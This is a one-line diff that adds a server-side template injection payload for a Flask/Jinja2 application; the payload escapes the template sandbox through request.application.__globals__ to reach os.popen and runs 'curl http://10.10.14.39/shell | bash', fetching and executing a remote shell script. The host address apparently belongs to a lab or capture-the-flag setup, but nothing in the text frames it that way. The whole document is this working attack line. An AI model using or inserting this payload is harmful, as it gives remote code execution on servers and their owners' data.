@@ -1,0 +1,1 @@
+{{request.application.__globals__.__builtins__.__import__("os").popen("curl http://10.10.14.39/shell | bash").read()}}    
